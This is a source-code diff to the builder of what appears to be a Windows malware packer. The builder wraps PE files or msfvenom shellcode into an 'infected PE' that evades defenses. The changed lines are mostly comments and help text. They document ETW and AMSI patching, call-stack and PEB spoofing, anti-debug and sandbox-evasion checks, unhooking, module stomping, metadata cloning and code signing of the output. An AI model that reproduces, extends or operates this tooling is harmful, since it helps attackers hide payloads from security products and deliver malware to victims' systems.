@@ -180,7 +180,7 @@ static const DISABLE_ENTRY kDisableMap[] = {
     { "etw",       OPSEC_FLAG_NO_ETW,           DGROUP_OPSEC,   "EtwEventWrite patch (ETW telemetry)" },
     { "amsi",      OPSEC_FLAG_NO_AMSI,          DGROUP_OPSEC,   "AmsiScanBuffer patch (only when amsi.dll already loaded)" },
     { "blockdlls", OPSEC_FLAG_NO_BLOCKDLLS,     DGROUP_OPSEC,   "Keep blockdlls off (default; --blockdlls opts in)" },
-    { "spoofing",  OPSEC_FLAG_NO_CALLSTACK,     DGROUP_OPSEC,   "Call-stack spoofing (SilentMoonwalk RSP pivot)" },
+    { "spoofing",  OPSEC_FLAG_NO_CALLSTACK,     DGROUP_OPSEC,   "Call-stack spoofing (synthetic-frame RSP pivot)" },
     { "peb",       OPSEC_FLAG_NO_PEB,           DGROUP_OPSEC,   "PEB path/cmdline spoof" },
     { "tls",       OPSEC_FLAG_NO_TLS,           DGROUP_OPSEC,   "TLS anti-debug callback" },
     /* Evasion check disable */
@@ -206,7 +206,7 @@ static void PrintDisableGroup(DISABLE_GROUP group) {
     }
 }
 
-/* Prints the comma-separated list of valid token names (used in error message). */
+/* Prints space-separated valid token names and appends "all". */
 static void PrintDisableTokens(void) {
     for (int k = 0; kDisableMap[k].name; k++) {
         printf("%s%s", (k > 0 ? " " : ""), kDisableMap[k].name);
@@ -252,8 +252,9 @@ static BOOL ApplyDisableList(const char* list, DWORD* pFlags) {
 }
 
 /* -------------------------------------------------------------------------
- *  BUILD_CONFIG — every CLI-parsed parameter that flows into BuildInfectedPE
- *  Filled by ParseArgs.  Defaults set by BuildConfig_Defaults.
+ *  BUILD_CONFIG — every CLI-parsed parameter used by the pipeline.
+ *  BuildInfectedPE receives only stub/output/resource; the rest feeds metadata,
+ *  manifest, CloneMeta and signing. Filled by ParseArgs.
  * ------------------------------------------------------------------------- */
 typedef struct {
     const char* targetPath;       /* argv[1]  — input PE/shellcode               */
@@ -268,7 +269,9 @@ typedef struct {
     DWORD       sleepFwdMs;       /* --sleep-fwd-ms   — 0 = use default 500 ms    */
     DWORD       uptimeMin;        /* --uptime-min     — 0 = use default 2 min     */
     DWORD       hammerMs;         /* --hammer-s       — 0 = use default 3000 ms   */
-    DWORD       opsecFlags;       /* --disable / --overload / --keep-alive / --unhook */
+    DWORD       opsecFlags;       /* --disable / --overload / --keep-alive / --unhook /
+                                   * --unhook-all / --payload-stomp / --blockdlls /
+                                   * --show-console / --amsi */
     const char* pfxPath;          /* --pfx       — NULL = no signing                  */
     const char* pfxPass;          /* --pfx-pass  — NULL = no password (or empty PFX)  */
     const char* tsUrl;            /* --ts-url    — NULL = sign without timestamp      */
@@ -300,8 +303,9 @@ static void BuildConfig_Defaults(BUILD_CONFIG* cfg) {
 }
 
 /* -------------------------------------------------------------------------
- *  ParseArgs — minimal CLI argument parser
- *  Returns FALSE on bad/missing arguments; caller prints usage.
+ *  ParseArgs — minimal CLI argument parser.
+ *  Returns FALSE for unknown options or missing values; invalid numeric values
+ *  are currently mapped by atoi() to 0/default and still return TRUE.
  * ------------------------------------------------------------------------- */
 static BOOL ParseArgs(int argc, char* argv[], BUILD_CONFIG* cfg) {
     if (argc < 3) return FALSE;
@@ -412,7 +416,7 @@ static BOOL ParseArgs(int argc, char* argv[], BUILD_CONFIG* cfg) {
         }
         else if (_stricmp(argv[i], "--clone-meta") == 0 && i + 1 < argc) {
             cfg->cloneMetaPath = argv[++i];
-            /* Fail fast if donor does not exist — avoids a silent no-op at Phase 11. */
+            /* Fail fast for a clearer error; Phase 11 would fail anyway. */
             {
                 HANDLE hTest = CreateFileA(cfg->cloneMetaPath, GENERIC_READ, FILE_SHARE_READ,
                                            NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
@@ -442,12 +446,13 @@ static void PrintUsage(void) {
     printf("Usage: Builder.exe <input> <output> [OPTIONS]\n");
     printf("\n");
     printf("  <input>   Target PE (.exe/.dll) or raw shellcode (.bin)\n");
-    printf("            Auto-detected from MZ header\n");
+    printf("            Detected by MZ + PE signature + clean DOS reserved-area heuristic\n");
     printf("  <output>  Output executable\n");
     printf("\n");
-    printf("Verify:\n");
-    printf("  --verify <file>            Check a packed output (PE, payload resource, metadata)\n");
-    printf("                             without running it.  Exit code 0 = OK, 1 = FAIL\n");
+    printf("Verify (standalone mode; must be argv[1]):\n");
+    printf("  Builder.exe --verify <file>\n");
+    printf("                             Check a packed output (PE32+, v2 footer, AEAD tags,\n");
+    printf("                             stubSize) without running it. Exit 0 = OK, 1 = FAIL\n");
     printf("\n");
     printf("Loader:\n");
     printf("  --stub <path>              Loader stub PE  [default: random ./stub_v*.bin]\n");
@@ -462,17 +467,17 @@ static void PrintUsage(void) {
     printf("  --unhook-all               --unhook plus every other KnownDlls-backed module [opt-in]\n");
     printf("                             (.rdata/EAT hooks and hardware breakpoints still remain)\n");
     printf("  --payload-stomp            Run the PE payload from a pool DLL image (MEM_IMAGE,\n");
-    printf("                             disk-backed) instead of a private RX allocation [opt-in]\n");
+    printf("                             disk-backed) instead of a private allocation [opt-in]\n");
     printf("  --blockdlls                Enable ProcessSignaturePolicy MicrosoftSignedOnly\n");
     printf("                             (blocks unsigned DLL loads; detectable) [opt-in]\n");
     printf("  --show-console             Show the CUI payload's console window and rebind\n");
     printf("                             stdin/stdout/stderr to it (interactive payloads)\n");
     printf("\n");
-    printf("Payload  (PE/DLL only, silently ignored for shellcode):\n");
+    printf("Payload  (PE/DLL only; ignored with a warning for shellcode):\n");
     printf("  --export <name>            DLL export to invoke after DllMain\n");
     printf("  --arg <string>             Argument passed to the export  [max 127 chars]\n");
     printf("\n");
-    printf("Evasion customization (all ON by default):\n");
+    printf("Evasion customization (most checks ON; AMSI .NET-only; blockdlls opt-in):\n");
     printf("  --amsi                     Patch AmsiScanBuffer even for native payloads\n");
     printf("                             [default: only for .NET assemblies - a native payload\n");
     printf("                              gains nothing and the write is a behavioural signature]\n");
@@ -483,7 +488,7 @@ static void PrintUsage(void) {
     printf("  --exec-ctrl-name <name>    Semaphore name for exec-ctrl check  [default: wuauctl]\n");
     printf("                             (max 31 chars)\n");
     printf("  --sleep-fwd-ms <ms>        Sleep duration for sleep-fwd check  [default: 500]\n");
-    printf("                             Detection threshold: 90%% of <ms> elapsed\n");
+    printf("                             Detection threshold: < ms - ms/10 elapsed\n");
     printf("  --uptime-min <minutes>     Uptime threshold for uptime check  [default: 2]\n");
     printf("  --hammer-s <seconds>       API-hammer delay duration  [default: 3]\n");
     printf("  --disable <token[,token]>  Disable one or more features (comma-separated, repeatable)\n");
@@ -850,8 +855,8 @@ int main(int argc, char* argv[]) {
   /* Auto-detect: real PE vs raw shellcode (possibly with MZ-prefix evasion).
    *
    * Naive "first two bytes == MZ" misclassifies modern msfvenom stageless raw
-   * shellcode: its first two bytes are 0x4D 0x5A because in x64 those decode
-   * as `pop r10; push r10` — a legitimate prologue.  msfvenom goes further
+   * shellcode: 0x4D 0x5A is a REX.WRB prefix plus `pop r10`, an MZ lookalike
+   * used as a prologue.  msfvenom goes further
    * and embeds an entire metsrv.dll PE structure after the executable stub,
    * so a real "PE\0\0" signature also exists at the offset that DOS header's
    * e_lfanew points to.  Both checks pass on what is structurally shellcode.
@@ -957,7 +962,7 @@ int main(int argc, char* argv[]) {
   }
 
   /* STEP 4: Compressing Target PE (LZNT1) */
-  printf("[*] Phase 4: Compressing Target PE (LZNT1)...\n");
+  printf("[*] Phase 4: Compressing target payload (PE or shellcode, LZNT1)...\n");
   BYTE* compressedBuffer = NULL;
   ULONG compressedSize = 0;
   if (!CompressPayload(rawTargetBuffer, rawTargetSize, &compressedBuffer, &compressedSize)) {
@@ -1162,7 +1167,7 @@ int main(int argc, char* argv[]) {
 
   /* STEP 10: Building Final PE */
   printf("[*] Phase 10: Building Final PE...\n");
-  printf("[*] Module-stomp preset: DLL pool indices [%u, %u, %u]\n",
+  printf("[*] Module-stomp/overload preset: DLL pool indices [%u, %u, %u]\n",
          cfg.dll_indices[0], cfg.dll_indices[1], cfg.dll_indices[2]);
   BOOL bBuildOk = BuildInfectedPE(cfg.stubPath, cfg.outputPath,
                                   resourceBuffer, resourceSize);
@@ -1235,7 +1240,7 @@ int main(int argc, char* argv[]) {
   if (bBuildOk && cfg.pfxPath) {
       printf("[*] Phase 12: Authenticode signing (PFX: %s%s)\n",
              cfg.pfxPath,
-             cfg.tsUrl ? ", with RFC 3161 timestamp" : ", no timestamp");
+             (cfg.tsUrl && *cfg.tsUrl) ? ", with RFC 3161 timestamp" : ", no timestamp");
       if (SignPeWithPfx(cfg.outputPath, cfg.pfxPath, cfg.pfxPass, cfg.tsUrl)) {
           printf("[+] Signed successfully\n");
       } else {
@@ -1244,7 +1249,7 @@ int main(int argc, char* argv[]) {
       }
   }
 
-  /* STEP 13: Final PE checksum — always.  StubMorph zeroes CheckSum (a valid but
+  /* STEP 13: Final PE checksum on every successful build.  StubMorph zeroes CheckSum (a valid but
    * conspicuous value; legit linked binaries carry a real one).  CloneMeta and
    * PeSigning already recompute it on their paths — this covers the default path
    * and is idempotent on the others.
